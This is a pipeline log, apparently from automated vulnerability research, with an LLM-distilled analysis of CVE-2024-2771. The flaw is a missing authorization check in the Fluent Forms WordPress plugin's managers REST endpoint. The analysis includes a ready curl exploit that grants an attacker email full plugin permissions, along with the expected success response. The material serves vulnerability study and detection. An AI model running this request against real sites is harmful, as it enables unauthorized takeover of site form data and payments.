@@ -1,0 +1,73 @@
+2026-08-09 22:19:19,237 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-q774-r932-hjpq
+2026-08-09 22:19:19,237 - INFO     - Advisory ID: GHSA-q774-r932-hjpq
+2026-08-09 22:19:19,238 - INFO     - Fetching via web scraping...
+2026-08-09 22:19:20,422 - INFO     - Found CVE ID(s): CVE-2024-2771
+2026-08-09 22:19:20,424 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 22:19:21,441 - INFO     - Fetching content from URL using undetected-chromedriver: https://plugins.trac.wordpress.org/changeset/3088078/fluentform/trunk/app/Http/Policies/RoleManagerPolicy.php...
+2026-08-09 22:19:37,304 - INFO     - Fetching content from URL using undetected-chromedriver: https://www.wordfence.com/threat-intel/vulnerabilities/id/071195d6-3452-4241-a8d3-92efc84e4850?source=cve...
+2026-08-09 22:19:52,668 - INFO     - Found CVE ID(s): CVE-2024-2771, CVE-2026-17571, CVE-2026-17567, CVE-2026-11881, CVE-2026-16655, CVE-2026-5069, CVE-2026-5395, CVE-2026-5396, CVE-2026-6828, CVE-2026-6344, CVE-2026-4160
+2026-08-09 22:20:14,500 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 22:20:18,338 - INFO     - Distilled thought-template:
+### Vulnerability Class: Missing Authorization / Privilege Escalation in Contact Form Plugin by Fluent Forms <= 5.1.16 (CVE-2024-2771, CWE-862)
+
+**Core Principle / Root Cause**: The vulnerability stems from a missing capability check on a sensitive WordPress REST API endpoint (`/wp-json/fluentform/v1/managers`). The application fails to verify whether the incoming request originates from an authenticated user with administrative or appropriate management privileges before processing state-changing actions. This allows unauthenticated attackers to invoke endpoint methods that grant arbitrary email addresses full plugin management permissions and delete manager accounts.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The target endpoint exposed by the WordPress REST API is `POST /wp-json/fluentform/v1/managers`.
+- **Authentication Bypass**: Because no authentication or authorization headers (such as a valid nonce or high-privileged cookie) are required or validated by the endpoint logic, unauthenticated clients can successfully issue requests.
+- **Payload Structure**: The request expects a JSON body containing a `manager` object with target attributes, specifically an `email` address and an array of high-privilege permissions (e.g., `fluentform_full_access`, `fluentform_settings_manager`).
+- **State Manipulation**: Upon processing the payload, the application saves or updates the manager record in the database, effectively elevating the specified email address to a privileged tier within the plugin's scope. Additionally, the same lack of checks allows unauthorized deletion of existing manager records.
+
+**Detection / Verification Strategy**:
+1. Identify WordPress installations running the Contact Form Plugin by Fluent Forms in versions `5.1.16` or lower.
+2. Send an unauthenticated HTTP `POST` request to the target's REST API endpoint (`/wp-json/fluentform/v1/managers`) with a JSON payload containing an arbitrary email address and elevated plugin permissions.
+3. Verify success by inspecting the HTTP response code (`200 OK`) and the JSON response body confirming that the manager has been saved with the requested permissions.
+
+**Concrete Example Analysis**:
+The provided exploit utilizes a `curl` command to send an unauthenticated `POST` request targeting the vulnerable REST API route:
+
+```bash
+# 1. Grant full Fluent Forms permissions to an arbitrary email
+curl -i -X POST "http://TARGET/wp-json/fluentform/v1/managers" \
+     -H "Content-Type: application/json" \
+     -d '{
+           "manager": {
+             "email": "attacker@example.com",
+             "permissions": [
+               "fluentform_dashboard_access",
+               "fluentform_forms_manager",
+               "fluentform_entries_viewer",
+               "fluentform_manage_entries",
+               "fluentform_view_payments",
+               "fluentform_manage_payments",
+               "fluentform_settings_manager",
+               "fluentform_full_access"
+             ]
+           }
+         }'
+```
+
+**Outcome**: When successfully executed against a vulnerable instance, the server processes the request without authorization checks, returning an HTTP `200 OK` status and confirming the creation/update of the manager record:
+
+```json
+HTTP/1.1 200 OK
+{
+  "message": "Manager has been saved.",
+  "manager": {
+    "id": 2,
+    "email": "attacker@example.com",
+    "permissions": [
+      "fluentform_dashboard_access",
+      "fluentform_forms_manager",
+      "fluentform_entries_viewer",
+      "fluentform_manage_entries",
+      "fluentform_view_payments",
+      "fluentform_manage_payments",
+      "fluentform_settings_manager",
+      "fluentform_full_access"
+    ]
+  }
+}
+```
+
+The accompanying screenshot confirms that executing this request successfully modifies the plugin state and returns the expected success confirmation payload.
